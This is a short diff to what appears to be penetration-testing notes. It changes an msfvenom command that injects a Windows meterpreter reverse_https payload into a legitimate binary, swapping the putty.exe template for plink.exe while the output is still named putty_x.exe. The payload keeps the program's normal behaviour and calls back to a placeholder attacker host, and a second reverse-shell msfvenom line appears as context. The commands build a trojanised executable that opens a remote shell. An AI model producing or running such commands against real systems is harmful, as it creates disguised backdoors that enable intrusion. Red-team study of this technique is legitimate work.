@@ -122,7 +122,7 @@ msfvenom -p windows/meterpreter/reverse_https LHOST=<ATTACKER_IP> LPORT=443 \
 ```bash
 # Inject payload into legitimate signed binary, preserve original behavior
 msfvenom -p windows/x64/meterpreter/reverse_https LHOST=<ATTACKER_IP> LPORT=443 \
-  -x /usr/share/windows-resources/binaries/putty.exe -k \
+  -x /usr/share/windows-resources/binaries/plink.exe -k \
   -f exe -o putty_x.exe
 
 # -x : template
